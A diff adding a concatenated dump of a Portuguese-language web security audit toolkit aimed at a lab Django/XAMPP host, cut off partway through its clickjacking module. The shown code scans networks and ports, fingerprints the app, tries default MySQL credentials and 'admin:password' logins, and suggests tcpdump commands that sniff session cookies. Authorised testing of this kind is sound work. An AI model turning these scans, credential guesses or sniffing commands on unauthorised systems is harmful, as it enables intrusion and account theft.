@@ -1,0 +1,2830 @@
+﻿# ESTRUTURA DO PROJETO
+lib\__init__.py
+lib\common.py
+lib\config.py
+modules\__init__.py
+modules\m00_discover.py
+modules\m01_reach.py
+modules\m02_ports.py
+modules\m03_finger.py
+modules\m04_tls.py
+modules\m05_headers.py
+modules\m06_cookies.py
+modules\m07_methods.py
+modules\m08_clickjack.py
+modules\m09_csrf.py
+modules\m10_host.py
+modules\m11_debug.py
+modules\m12_files.py
+modules\m13_paths.py
+modules\m14_admin.py
+modules\m15_dump.py
+modules\m16_enum.py
+modules\m17_brute.py
+modules\m18_sqlmap.py
+modules\m19_mysql.py
+modules\m20_xampp.py
+modules\m21_nikto.py
+modules\m22_report.py
+modules\m23_post.py
+modules\m24_eol.py
+nexus_menu.py
+
+# ==========================================================
+# FICHEIRO: lib\__init__.py
+# ==========================================================
+
+# ==========================================================
+# FICHEIRO: lib\common.py
+# ==========================================================
+"""UtilitÃ¡rios partilhados: HTTP, shell, contexto de sessÃ£o e contrato de achados."""
+
+import http.cookiejar
+import os
+import re
+import socket
+import ssl
+import subprocess
+import time
+import uuid
+from datetime import datetime
+from urllib import error, parse, request
+
+from . import config
+
+_SSL = ssl.create_default_context()
+_SSL.check_hostname = False
+_SSL.verify_mode = ssl.CERT_NONE
+
+CJ = http.cookiejar.CookieJar()
+_OPENER = request.build_opener(
+    request.HTTPCookieProcessor(CJ),
+    request.HTTPSHandler(context=_SSL),
+)
+
+
+class _NoRedirect(request.HTTPRedirectHandler):
+    def redirect_request(self, *a, **k):
+        return None
+
+
+_OPENER_NOREDIR = request.build_opener(
+    request.HTTPCookieProcessor(CJ),
+    request.HTTPSHandler(context=_SSL),
+    _NoRedirect(),
+)
+
+
+def now():
+    return datetime.now().astimezone().isoformat(timespec="seconds")
+
+
+def novo_id():
+    return uuid.uuid4().hex[:8]
+
+
+def cronometro():
+    return time.perf_counter()
+
+
+def sh(cmd, timeout=300, cwd=None):
+    t0 = time.perf_counter()
+    try:
+        p = subprocess.run(
+            cmd, shell=isinstance(cmd, str), cwd=cwd,
+            capture_output=True, text=True, timeout=timeout,
+        )
+        out = p.stdout or ""
+        if p.stderr:
+            out += "\n[stderr]\n" + p.stderr
+        return p.returncode, out, round(time.perf_counter() - t0, 2)
+    except subprocess.TimeoutExpired as e:
+        so = e.stdout.decode() if isinstance(e.stdout, bytes) else (e.stdout or "")
+        return 124, f"[TIMEOUT {timeout}s]\n{so}", round(time.perf_counter() - t0, 2)
+    except FileNotFoundError:
+        nome = cmd[0] if isinstance(cmd, list) else cmd.split()[0]
+        return 127, f"[ferramenta ausente: {nome}]", 0.0
+    except Exception as e:
+        return 1, f"[erro: {e}]", 0.0
+
+
+def tcp_open(host, port, timeout=4):
+    try:
+        with socket.create_connection((host, port), timeout=timeout):
+            return True
+    except Exception:
+        return False
+
+
+def http(url, method="GET", data=None, extra_headers=None,
+         timeout=None, follow=True, host_header="__cfg__"):
+    hdrs = {"User-Agent": config.USER_AGENT}
+    hh = config.HOST_HEADER if host_header == "__cfg__" else host_header
+    if hh:
+        hdrs["Host"] = hh
+    if extra_headers:
+        hdrs.update(extra_headers)
+
+    body = None
+    if data is not None:
+        body = parse.urlencode(data).encode()
+        hdrs.setdefault("Content-Type", "application/x-www-form-urlencoded")
+
+    req = request.Request(url, data=body, headers=hdrs, method=method)
+    opener = _OPENER if follow else _OPENER_NOREDIR
+    t0 = time.perf_counter()
+    try:
+        with opener.open(req, timeout=timeout or config.HTTP_TIMEOUT) as r:
+            raw = r.read(600_000)
+            return {
+                "status": r.status,
+                "headers": dict(r.headers),
+                "set_cookie": r.headers.get_all("Set-Cookie") or [],
+                "body": raw.decode("utf-8", "replace"),
+                "url": r.geturl(),
+                "elapsed": round(time.perf_counter() - t0, 3),
+                "error": None,
+            }
+    except error.HTTPError as e:
+        raw = e.read(600_000) or b""
+        return {
+            "status": e.code,
+            "headers": dict(e.headers or {}),
+            "set_cookie": (e.headers.get_all("Set-Cookie") if e.headers else []) or [],
+            "body": raw.decode("utf-8", "replace"),
+            "url": url,
+            "elapsed": round(time.perf_counter() - t0, 3),
+            "error": f"HTTP {e.code}",
+        }
+    except Exception as e:
+        return {
+            "status": 0, "headers": {}, "set_cookie": [], "body": "",
+            "url": url, "elapsed": round(time.perf_counter() - t0, 3), "error": str(e),
+        }
+
+
+def csrf(url_path, ctx):
+    r = http(ctx.url(url_path))
+    m = re.search(r'name="csrfmiddlewaretoken" value="([^"]+)"', r["body"])
+    tok = m.group(1) if m else None
+    cookie = next((c.value for c in CJ if c.name == "csrftoken"), None)
+    return cookie, tok, r
+
+
+def post_form(ctx, url_path, fields, referer_path=None, follow=True):
+    cookie, tok, _ = csrf(url_path, ctx)
+    data = dict(fields)
+    if tok:
+        data["csrfmiddlewaretoken"] = tok
+    hdrs = {}
+    if cookie:
+        hdrs["X-CSRFToken"] = cookie
+    if referer_path:
+        hdrs["Referer"] = ctx.url(referer_path)
+    return http(ctx.url(url_path), "POST", data=data,
+                extra_headers=hdrs, follow=follow)
+
+
+def login(ctx, user, pw):
+    """True se 302 (sucesso). False se 200 (credenciais erradas) ou 403."""
+    r = post_form(ctx, "/login/", {"nickname": user, "password": pw}, follow=False)
+    return r["status"] == 302, r
+
+
+def trunc(s):
+    if s is None:
+        return ""
+    return s if len(s) <= config.MAX_OUTPUT else s[:config.MAX_OUTPUT] + "\n[...TRUNCADO...]"
+
+
+def snippet(text, needle, largura=120):
+    i = text.lower().find(needle.lower())
+    if i < 0:
+        return ""
+    return text[max(0, i - largura):i + largura].replace("\n", " ")
+
+
+def achado(sev, titulo, evidencia, impacto, explorar=None, corrigir=""):
+    if isinstance(explorar, (list, tuple)):
+        exp = [str(e) for e in explorar if str(e).strip()]
+    elif explorar:
+        exp = [str(explorar)]
+    else:
+        exp = []
+    return {
+        "sev": sev,
+        "titulo": titulo,
+        "evidencia": evidencia,
+        "impacto": impacto,
+        "explorar": exp,
+        "corrigir": corrigir,
+    }
+
+
+class Ctx:
+    def __init__(self, sess_dir):
+        self.host = config.TARGET_IP
+        self.port = config.TARGET_PORT
+        self.base_url = config.BASE_URL
+        self.host_header = config.HOST_HEADER
+        self.timeout = config.HTTP_TIMEOUT
+        self.sess_dir = sess_dir
+        self.logdir = os.path.join(sess_dir, "logs")
+        self.evidir = os.path.join(sess_dir, "evidencias")
+        self.state = {}
+        self.cmds = []
+        os.makedirs(self.logdir, exist_ok=True)
+        os.makedirs(self.evidir, exist_ok=True)
+
+    @property
+    def target(self):
+        return self.host
+
+    @target.setter
+    def target(self, valor):
+        self.host = valor
+
+    def url(self, path=""):
+        return self.base_url.rstrip("/") + "/" + path.lstrip("/")
+
+    def xampp(self, path="", porta=None):
+        return f"http://{self.host}:{porta or config.XAMPP_PORTS[0]}/{path.lstrip('/')}"
+
+    def cmd(self, c):
+        self.cmds.append(c if isinstance(c, str) else " ".join(map(str, c)))
+
+    def log(self, mid, texto):
+        p = os.path.join(self.logdir, f"{mid}_{int(time.time())}.log")
+        with open(p, "w", encoding="utf-8") as f:
+            f.write(texto)
+        return p
+
+    def evidencia(self, nome, conteudo):
+        p = os.path.join(self.evidir, nome)
+        with open(p, "w", encoding="utf-8") as f:
+            f.write(conteudo)
+        return p
+
+
+def resultado(output="", achados=None, sev=None):
+    achados = achados or []
+    if sev is None:
+        ordem = {"crit": 4, "alto": 3, "medio": 2, "baixo": 1, "info": 0}
+        sev = max(
+            (a.get("sev", "info") if isinstance(a, dict) else "info" for a in achados),
+            key=lambda s: ordem.get(s, 0),
+            default="info",
+        )
+    return {"output": output, "achados": achados, "sev": sev}
+
+# ==========================================================
+# FICHEIRO: lib\config.py
+# ==========================================================
+"""Alvos e parÃ¢metros. Ajusta antes de correr."""
+
+TARGET_IP   = "192.168.20.13"
+TARGET_PORT = 8000
+BASE_URL    = f"http://{TARGET_IP}:{TARGET_PORT}"
+
+XAMPP_PORTS = [80, 8080]
+MYSQL_HOST  = TARGET_IP
+MYSQL_PORT  = 3306
+DB_NAME     = "bd_torneios"
+
+# pares testados por ordem; o 1130 (host nÃ£o autorizado) Ã© o esperado aqui
+DB_USERS = [("root", ""), ("root", "root"), ("root", "password"), ("root", "xampp"),
+            ("nexus", ""), ("nexus", "nexus"), ("admin", ""), ("django", "")]
+
+KALI_IP     = "192.168.40.11"
+HOST_HEADER = "localhost"     # ALLOWED_HOSTS restrito; None para usar o IP
+
+USER_AGENT  = "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) NexusAudit/2.0"
+PORTS_TOP   = "21,22,25,80,443,3306,8000,8080,8443,33060"
+HTTP_TIMEOUT = 12
+MAX_OUTPUT   = 50000
+BRUTE_LIMIT  = 60
+
+# fim de suporte (para o mÃ³dulo de versÃµes)
+EOL = {
+    "PHP 8.2":     "suporte de seguranÃ§a terminou em 2025-12-08",
+    "MariaDB 10.3": "fim de vida em 2023-05-23",
+    "WSGIServer":  "runserver â€” servidor de desenvolvimento, nÃ£o de produÃ§Ã£o",
+}
+
+# ==========================================================
+# FICHEIRO: modules\__init__.py
+# ==========================================================
+
+# ==========================================================
+# FICHEIRO: modules\m00_discover.py
+# ==========================================================
+"""M00 â€” descobre o alvo na rede local. Escreve ctx.host / ctx.port / ctx.base_url."""
+
+import ipaddress
+import re
+import shutil
+import socket
+import subprocess
+import sys
+
+from lib import common
+
+META = {"id": "M00"}
+
+TIMEOUT = 2
+PORTAS_FP = [8000, 80, 8080, 3306]
+SINAIS = {
+    b"WSGIServer": 40,
+    b"DisallowedHost": 30,
+    b"csrfmiddlewaretoken": 20,
+    b"XAMPP": 25,
+    b"phpMyAdmin": 15,
+    b"Apache/2.4": 10,
+}
+SCORE_MIN = 30
+
+
+def _run(cmd, timeout=120):
+    try:
+        p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+        return p.returncode, (p.stdout or "") + (p.stderr or "")
+    except FileNotFoundError:
+        return 127, "comando ausente"
+    except subprocess.TimeoutExpired:
+        return 124, "timeout"
+    except Exception as e:
+        return 99, str(e)
+
+
+def _subredes(ctx):
+    forcada = getattr(ctx, "rede", None)
+    if forcada:
+        return [str(ipaddress.ip_network(forcada, strict=False))]
+    _, out = _run(["ip", "-4", "-o", "addr"], timeout=10)
+    redes = []
+    for m in re.finditer(r"inet (\d+\.\d+\.\d+\.\d+)/(\d+)", out):
+        ip, pref = m.group(1), int(m.group(2))
+        if ip.startswith("127.") or pref >= 31:
+            continue
+        redes.append(str(ipaddress.ip_network(f"{ip}/{pref}", strict=False)))
+    return redes
+
+
+def _sweep_tcp(red):
+    vivos = []
+    for ip in ipaddress.ip_network(red).hosts():
+        ip = str(ip)
+        for porta in PORTAS_FP:
+            s = socket.socket()
+            s.settimeout(0.35)
+            try:
+                if s.connect_ex((ip, porta)) == 0:
+                    vivos.append(ip)
+                    break
+            finally:
+                s.close()
+    return sorted(set(vivos))
+
+
+def _vivos(red):
+    if shutil.which("arp-scan"):
+        _, out = _run(["arp-scan", "--plain", "--ignoredups", red], timeout=180)
+        hosts = re.findall(r"^(\d+\.\d+\.\d+\.\d+)", out, re.M)
+        if hosts:
+            return sorted(set(hosts))
+    if shutil.which("nmap"):
+        _, out = _run(["nmap", "-sn", "-PR", "-T4", "--max-retries", "1", red])
+        hosts = re.findall(r"Nmap scan report for (\d+\.\d+\.\d+\.\d+)", out)
+        if hosts:
+            return sorted(set(hosts))
+    return _sweep_tcp(red)
+
+
+def _fingerprint(host):
+    score, abertas, marcas = 0, [], set()
+    for porta in PORTAS_FP:
+        s = socket.socket()
+        s.settimeout(TIMEOUT)
+        try:
+            if s.connect_ex((host, porta)) != 0:
+                continue
+        finally:
+            s.close()
+        abertas.append(porta)
+        try:
+            s = socket.socket()
+            s.settimeout(TIMEOUT)
+            s.connect((host, porta))
+            s.sendall(f"GET / HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n".encode())
+            dados = s.recv(4096)
+            s.close()
+        except Exception:
+            continue
+        for sinal, peso in SINAIS.items():
+            nome = sinal.decode()
+            if sinal in dados and nome not in marcas:
+                marcas.add(nome)
+                score += peso
+    if 3306 in abertas:
+        score += 5
+    if 8000 in abertas:
+        score += 10
+    return score, abertas, sorted(marcas)
+
+
+def run(ctx):
+    out, f = [], []
+    redes = _subredes(ctx)
+    if not redes:
+        f.append(common.achado(
+            "baixo", "Sem subrede local detectada",
+            "ip -4 addr nÃ£o devolveu rede utilizÃ¡vel",
+            "M00 nÃ£o consegue descobrir o alvo; mantÃ©m-se o configurado.",
+            explorar=["definir ctx.rede ou usar --rede 192.168.x.0/24"],
+            corrigir=""))
+        return common.resultado("\n".join(out), f)
+
+    candidatos = []
+    for red in redes:
+        out.append(f"[rede] {red}")
+        for host in _vivos(red):
+            score, abertas, marcas = _fingerprint(host)
+            out.append(f"{host} score={score} portas={abertas} marcas={marcas}")
+            if score:
+                candidatos.append({
+                    "host": host, "score": score,
+                    "portas": abertas, "marcas": marcas,
+                })
+    candidatos.sort(key=lambda c: c["score"], reverse=True)
+
+    tabela = "\n".join(
+        f"  {c['host']:<16} score={c['score']:<3} portas={c['portas']} marcas={c['marcas']}"
+        for c in candidatos[:10]) or "  (nenhum host com portas de aplicaÃ§Ã£o)"
+
+    melhor = next((c for c in candidatos if c["score"] >= SCORE_MIN), None)
+    if not melhor:
+        f.append(common.achado(
+            "medio", "Alvo nÃ£o identificado automaticamente", tabela,
+            "Os mÃ³dulos seguintes usariam um alvo provavelmente errado.",
+            explorar=["--rede 192.168.x.0/24", "--alvo IP:8000"],
+            corrigir="Garantir que a app estÃ¡ a correr e que 8000/80 respondem."))
+        return common.resultado("\n".join(out), f)
+
+    porta = 8000 if 8000 in melhor["portas"] else (
+        80 if 80 in melhor["portas"] else melhor["portas"][0])
+    ctx.host = melhor["host"]
+    ctx.port = porta
+    ctx.base_url = f"http://{melhor['host']}:{porta}"
+    ctx.state["alvos"] = [c["host"] for c in candidatos[:10]]
+
+    f.append(common.achado(
+        "info", f"Alvo seleccionado: {ctx.base_url}",
+        f"score {melhor['score']} | portas {melhor['portas']} | marcas {melhor['marcas']}\n{tabela}",
+        "Define o alvo dos mÃ³dulos seguintes; remove o IP fixo do cÃ³digo.",
+        explorar=[f"curl -sI {ctx.base_url}"],
+        corrigir=""))
+
+    if len(candidatos) > 1:
+        f.append(common.achado(
+            "info", f"{len(candidatos)} candidatos encontrados, escolhido o de maior score",
+            tabela, "Ambiguidade se existirem servidores idÃªnticos na rede.",
+            explorar=["correr com --alvo para fixar manualmente"],
+            corrigir=""))
+
+    return common.resultado("\n".join(out), f)
+
+
+if __name__ == "__main__":
+    class C:
+        host = target = port = base_url = rede = None
+        def log(self, *a): return ""
+    c = C()
+    if len(sys.argv) > 1:
+        c.rede = sys.argv[1]
+    r = run(c)
+    print(r.get("output", ""))
+    for a in r["achados"]:
+        print(a["sev"], "|", a["titulo"])
+    print("alvo ->", c.base_url)
+
+# ==========================================================
+# FICHEIRO: modules\m01_reach.py
+# ==========================================================
+"""M01 â€” alcance do host, ICMP e tabela de rota."""
+
+from lib import common
+
+META = {"id": "M01"}
+
+
+def run(ctx):
+    out, f = [], []
+    ctx.cmd(f"ping -c 3 {ctx.host}")
+    rc, o, _ = common.sh(["ping", "-c", "3", "-W", "2", ctx.host], timeout=20)
+    out.append(o)
+
+    if rc == 0:
+        f.append(common.achado(
+            "info", "Host responde a ICMP",
+            f"ping -c 3 {ctx.host} devolveu rc=0",
+            "Confirma conectividade L3 directa com o alvo.",
+            explorar=[f"ping -c 3 {ctx.host}"],
+            corrigir=""))
+        _, o2, _ = common.sh(["ping", "-c", "1", "-W", "2", ctx.host], timeout=8)
+        out.append(o2)
+    else:
+        f.append(common.achado(
+            "info", "Sem resposta ICMP",
+            f"ping -c 3 {ctx.host} devolveu rc={rc}",
+            "ICMP pode estar filtrado por firewall; usar sondas TCP nos mÃ³dulos seguintes.",
+            explorar=[f"nmap -Pn -sn {ctx.host}"],
+            corrigir=""))
+
+    _, o3, _ = common.sh(["ip", "route", "get", ctx.host], timeout=8)
+    out.append("\n[rota]\n" + o3)
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m02_ports.py
+# ==========================================================
+"""M02 â€” portas abertas, serviÃ§os e versÃµes (nmap)."""
+
+import re
+
+from lib import common, config
+
+META = {"id": "M02"}
+
+
+def run(ctx):
+    out, f = [], []
+    cmd = ["nmap", "-sT", "-Pn", "-n", "-p", config.PORTS_TOP, "--open",
+           "-sV", "--version-light", "-T4", "--host-timeout", "240s", ctx.host]
+    ctx.cmd(" ".join(cmd))
+    _, o, _ = common.sh(cmd, timeout=300)
+    o = "\n".join(l for l in str(o).splitlines() if not l.startswith("SF:"))
+    out.append(o)
+
+    abertas = sorted({m.group(1) for m in re.finditer(r"^(\d+)/tcp\s+open", o, re.M)},
+                     key=int)
+    out.append(f"\nportas abertas: {abertas}")
+
+    if "3306" in abertas:
+        f.append(common.achado(
+            "alto", "MySQL/MariaDB exposto Ã  rede",
+            f"3306/tcp aberto; versÃ£o {re.search(r'mysql\s+(.+)', o).group(1) if re.search(r'mysql\s+(.+)', o) else '?'}",
+            "SuperfÃ­cie de ataque directa Ã  base de dados; se a autenticaÃ§Ã£o ceder, "
+            "dÃ¡ acesso a todas as tabelas (incluindo passwords em texto limpo).",
+            explorar=[f"mysql -h {ctx.host} -u root --connect-timeout=5"],
+            corrigir="Ligar o MariaDB a 127.0.0.1 no my.ini ou filtrar 3306 por ACL."))
+
+    xampp = [p for p in ("80", "8080") if p in abertas]
+    if xampp:
+        f.append(common.achado(
+            "medio", f"Stack XAMPP exposta ({', '.join(xampp)})",
+            "Apache/PHP a servir fora da aplicaÃ§Ã£o Django",
+            "Acesso directo ao Apache/PHP: painel XAMPP, phpMyAdmin e htdocs.",
+            explorar=[f"curl -s http://{ctx.host}:{p}/dashboard/" for p in xampp],
+            corrigir="Publicar sÃ³ a porta da aplicaÃ§Ã£o e restringir com Require ip."))
+
+    if "8000" in abertas:
+        f.append(common.achado(
+            "medio", "Django em runserver",
+            "8000/tcp com WSGIServer CPython (servidor de desenvolvimento)",
+            "runserver Ã© mono-processo, sem hardening de estÃ¡ticos e recarrega com o cÃ³digo.",
+            explorar=[f"curl -sI {ctx.base_url}/"],
+            corrigir="Passar a gunicorn/waitress atrÃ¡s de IIS ou nginx."))
+
+    if not f:
+        f.append(common.achado("info", "Sem serviÃ§os de risco", str(abertas),
+                               "SuperfÃ­cie reduzida.", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m03_finger.py
+# ==========================================================
+"""M03 â€” fingerprint da aplicaÃ§Ã£o web."""
+
+import re
+from lib import common
+
+META = {"id": "M03"}
+
+
+def run(ctx):
+    out, f = [], []
+    ctx.cmd(f"whatweb {ctx.base_url}")
+    _, o, _ = common.sh(["whatweb", "--color=never", "-a", "3", ctx.base_url], timeout=90)
+    out.append(o)
+
+    r = common.http(ctx.url("/"))
+    out.append(f"\n[GET /] status={r['status']}")
+    for k, v in r["headers"].items():
+        out.append(f"  {k}: {v}")
+
+    srv = r["headers"].get("Server", "")
+    if srv:
+        f.append(common.achado(
+            "baixo", f"DivulgaÃ§Ã£o de banner Server: {srv}",
+            f"Server: {srv}",
+            "Facilita identificaÃ§Ã£o de versÃ£o e procura de CVEs conhecidos.",
+            explorar=[f"curl -sI {ctx.base_url}/"],
+            corrigir="Ocultar ou minimizar o cabeÃ§alho Server no proxy reverso."))
+
+    if "DisallowedHost" in r["body"]:
+        f.append(common.achado(
+            "baixo", "400 DisallowedHost exposto",
+            "Resposta contÃ©m excepÃ§Ã£o DisallowedHost do Django",
+            "Confirma stack Django e revela restriÃ§Ã£o de ALLOWED_HOSTS (usar Host: localhost).",
+            explorar=[f"curl -s -H 'Host: localhost' {ctx.base_url}/"],
+            corrigir="Desactivar DEBUG=True e configurar pÃ¡ginas de erro 400 genÃ©ricas."))
+
+    if re.search(r"Django", " ".join(r["headers"].values()) + r["body"][:4000], re.I):
+        f.append(common.achado(
+            "info", "Stack Django confirmada",
+            "Assinatura Django detectada nos cabeÃ§alhos ou corpo HTTP",
+            "Permite focar testes em rotas e misconfiguraÃ§Ãµes especÃ­ficas de Django.",
+            explorar=[f"whatweb -a 3 {ctx.base_url}"],
+            corrigir=""))
+
+    if not f:
+        f.append(common.achado(
+            "info", "Sem assinaturas Ã³bvias detectadas",
+            f"HTTP {r['status']}", "Fingerprint inconclusivo.",
+            explorar=[], corrigir=""))
+
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m04_tls.py
+# ==========================================================
+"""M04 â€” verificaÃ§Ã£o de HTTPS, redirect e certificado."""
+
+from lib import common
+
+META = {"id": "M04"}
+
+
+def run(ctx):
+    out, f = [], []
+    tls_ativo = False
+
+    for porta in (443, 8443):
+        if common.tcp_open(ctx.host, porta):
+            tls_ativo = True
+            cmd = ["openssl", "s_client", "-connect", f"{ctx.host}:{porta}",
+                   "-servername", ctx.host]
+            ctx.cmd(" ".join(cmd))
+            _, o, _ = common.sh(cmd, timeout=20)
+            out.append(o[:4000])
+            f.append(common.achado(
+                "info", f"TLS aberto na porta {porta}",
+                f"{ctx.host}:{porta} aceita ligaÃ§Ãµes TLS",
+                "ServiÃ§o HTTPS disponÃ­vel para validaÃ§Ã£o de certificado e cifras.",
+                explorar=[f"openssl s_client -connect {ctx.host}:{porta}"], corrigir=""))
+
+    if not tls_ativo:
+        f.append(common.achado(
+            "medio", "Sem serviÃ§o HTTPS nas portas 443/8443",
+            "Portas 443 e 8443 fechadas",
+            "Todo o trÃ¡fego (credenciais e cookies incluÃ­dos) circula em texto limpo.",
+            explorar=[f"nc -zv {ctx.host} 443 8443"],
+            corrigir="Terminar TLS num proxy reverso com certificado vÃ¡lido."))
+        return common.resultado("\n".join(out), f)
+
+    r = common.http(ctx.url("/"), follow=False)
+    loc = r["headers"].get("Location", "")
+    out.append(f"[GET / sem seguir] status={r['status']} Location={loc}")
+    if r["status"] not in (301, 302, 308):
+        f.append(common.achado(
+            "baixo", "Sem redirect automÃ¡tico para HTTPS",
+            f"GET / devolveu HTTP {r['status']}",
+            "Quem aceda por HTTP permanece em canal nÃ£o cifrado.",
+            explorar=[f"curl -sI {ctx.base_url}/"],
+            corrigir="ForÃ§ar redirect 301 de HTTP para HTTPS."))
+    elif loc.startswith("http://"):
+        f.append(common.achado(
+            "baixo", "Redirect fraco mantÃ©m HTTP", f"Location: {loc}",
+            "O redireccionamento nÃ£o promove para HTTPS.",
+            explorar=[f"curl -sI {ctx.base_url}/"],
+            corrigir="Alterar o destino do redirect para https://."))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m05_headers.py
+# ==========================================================
+"""M05 â€” auditoria de cabeÃ§alhos HTTP de seguranÃ§a."""
+
+from lib import common
+
+META = {"id": "M05"}
+
+CHECKS = {
+    "Strict-Transport-Security": (
+        "baixo", "HSTS ausente",
+        "Permite downgrade de HTTPS para HTTP.",
+        "Adicionar Strict-Transport-Security: max-age=31536000; includeSubDomains."),
+    "Content-Security-Policy": (
+        "medio", "CSP ausente",
+        "Sem defesa em profundidade contra XSS e injecÃ§Ã£o de scripts.",
+        "Definir uma polÃ­tica Content-Security-Policy restritiva."),
+    "X-Content-Type-Options": (
+        "baixo", "X-Content-Type-Options ausente",
+        "Permite MIME sniffing pelo browser.",
+        "Adicionar X-Content-Type-Options: nosniff."),
+    "Referrer-Policy": (
+        "baixo", "Referrer-Policy ausente",
+        "Pode vazar URLs internos ou parÃ¢metros sensÃ­veis no cabeÃ§alho Referer.",
+        "Adicionar Referrer-Policy: strict-origin-when-cross-origin."),
+    "Permissions-Policy": (
+        "info", "Permissions-Policy ausente",
+        "NÃ£o restringe APIs do browser (cÃ¢mara, microfone, geolocalizaÃ§Ã£o).",
+        "Adicionar Permissions-Policy restringindo funcionalidades nÃ£o usadas."),
+    "X-Frame-Options": (
+        "baixo", "X-Frame-Options ausente",
+        "A aplicaÃ§Ã£o pode ser embutida em iframes (clickjacking).",
+        "Adicionar X-Frame-Options: DENY ou frame-ancestors na CSP."),
+}
+
+
+def run(ctx):
+    r = common.http(ctx.url("/"))
+    out = [f"status={r['status']}"]
+    for k, v in r["headers"].items():
+        out.append(f"  {k}: {v}")
+
+    headers_lower = {k.lower() for k in r["headers"]}
+    f = []
+    for h, (sev, titulo, impacto, corrigir) in CHECKS.items():
+        if h.lower() not in headers_lower:
+            f.append(common.achado(
+                sev, titulo,
+                f"CabeÃ§alho {h} ausente em GET /",
+                impacto,
+                explorar=[f"curl -sI {ctx.base_url}/"],
+                corrigir=corrigir))
+
+    if not f:
+        f.append(common.achado(
+            "info", "CabeÃ§alhos de seguranÃ§a presentes",
+            "Todos os cabeÃ§alhos verificados foram encontrados.",
+            "Boa postura base de hardening HTTP.",
+            explorar=[], corrigir=""))
+
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m06_cookies.py
+# ==========================================================
+"""M06 â€” auditoria de flags de seguranÃ§a em cookies."""
+
+from lib import common
+
+META = {"id": "M06"}
+
+
+def _login(ctx, user, pw):
+    r = common.post_form(ctx, "/login/", {"nickname": user, "password": pw}, follow=False)
+    return any(c.startswith("sessionid") for c in r.get("set_cookie", [])), r
+
+
+def run(ctx):
+    out, f = [], []
+    for caminho in ("/", "/login/", "/registo/"):
+        r = common.http(ctx.url(caminho))
+        for c in r["set_cookie"]:
+            out.append(f"{caminho}  {c}")
+
+    csrf = next((c for c in common.http(ctx.url("/login/"))["set_cookie"]
+                 if c.startswith("csrftoken")), "")
+    if csrf:
+        if "secure" not in csrf.lower():
+            f.append(common.achado(
+                "medio", "Cookie csrftoken sem flag Secure",
+                f"Set-Cookie: {csrf.split(';')[0]} (sem Secure)",
+                "Em HTTP o token viaja em claro e Ã© legÃ­vel numa rede partilhada. "
+                "HttpOnly no csrftoken Ã© omitido de propÃ³sito (o JS usa-o).",
+                explorar=[f"tcpdump -i eth0 -A 'tcp port {ctx.port}' | grep -i csrftoken"],
+                corrigir="CSRF_COOKIE_SECURE = True (exige HTTPS)."))
+        if "samesite" not in csrf.lower():
+            f.append(common.achado(
+                "baixo", "Cookie csrftoken sem SameSite", csrf.split(";")[0],
+                "CSRF cross-site facilitado.",
+                explorar=[f"curl -sI {ctx.base_url}/login/ | grep -i set-cookie"],
+                corrigir="CSRF_COOKIE_SAMESITE = 'Lax'"))
+
+    creds = ctx.state.get("creds") or ("admin", "password")
+    ok, r_login = _login(ctx, *creds)
+    out.append(f"login {creds[0]}:{creds[1]} -> {'sessÃ£o criada' if ok else 'sem sessÃ£o'}")
+    if ok:
+        s = next((c for c in r_login.get("set_cookie", []) if c.startswith("sessionid")), "")
+        out.append(f"[sessÃ£o] sessionid: {s.split(';')[0] if s else '?'}")
+        if s and "httponly" not in s.lower():
+            f.append(common.achado(
+                "alto", "Cookie sessionid sem HttpOnly", s.split(";")[0],
+                "Permite roubo de sessÃ£o via XSS (document.cookie).",
+                explorar=[f"curl -sI {ctx.base_url}/login/ | grep -i sessionid"],
+                corrigir="SESSION_COOKIE_HTTPONLY = True."))
+        if s and "secure" not in s.lower():
+            f.append(common.achado(
+                "alto", "Cookie sessionid sem flag Secure", "sessionid em HTTP",
+                "Sniffing da rede entrega a conta autenticada sem brute force.",
+                explorar=[f"tcpdump -i eth0 -A 'tcp port {ctx.port}' | grep -i sessionid"],
+                corrigir="SESSION_COOKIE_SECURE = True + HTTPS."))
+    else:
+        f.append(common.achado(
+            "info", "Sem sessÃ£o para avaliar flags do sessionid",
+            f"login {creds[0]} falhou; ver M17",
+            "Cobertura parcial nesta ronda.", explorar=["correr M17 primeiro"], corrigir=""))
+
+    if not f:
+        f.append(common.achado("info", "Sem falhas nas flags de cookies",
+                               "Cookies analisados sem flags em falta",
+                               "Boa configuraÃ§Ã£o base.", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m07_methods.py
+# ==========================================================
+"""M07 â€” mÃ©todos HTTP."""
+
+from lib import common
+
+META = {"id": "M07"}
+
+
+def run(ctx):
+    out, f = [], []
+    for m in ("OPTIONS", "TRACE", "PUT", "DELETE", "PATCH"):
+        r = common.http(ctx.url("/"), method=m)
+        nota = " (403 = CSRF, nÃ£o 405)" if r["status"] == 403 else ""
+        out.append(f"{m:8} -> {r['status']}{nota}")
+        if m == "TRACE" and r["status"] == 200:
+            f.append(common.achado(
+                "baixo", "TRACE activo", "TRACE / -> 200",
+                "Cross-Site Tracing: permite ler cabeÃ§alhos e cookies via XSS.",
+                explorar=[f"curl -sX TRACE {ctx.base_url}/"],
+                corrigir="TraceEnable Off no servidor frontal."))
+        if m == "OPTIONS" and r["status"] == 200:
+            allow = r["headers"].get("Allow", "")
+            if allow:
+                out.append(f"  Allow: {allow}")
+    if not f:
+        f.append(common.achado("info", "MÃ©todos sem risco",
+                               "PUT/DELETE/PATCH rejeitados com 403",
+                               "SuperfÃ­cie de escrita limitada",
+                               explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m08_clickjack.py
+# ==========================================================
+"""M08 â€” clickjacking."""
+
+from lib import common
+
+META = {"id": "M08"}
+
+
+def run(ctx):
+    r = common.http(ctx.url("/"))
+    xfo = r["headers"].get("X-Frame-Options", "")
+    csp = r["headers"].get("Content-Security-Policy", "")
+    out = [f"X-Frame-Options: {xfo or '(ausente)'}",
+           f"CSP frame-ancestors: {'sim' if 'frame-ancestors' in csp else 'nÃ£o'}"]
+
+    f = []
+    if xfo.upper() in ("DENY", "SAMEORIGIN") or "frame-ancestors" in csp:
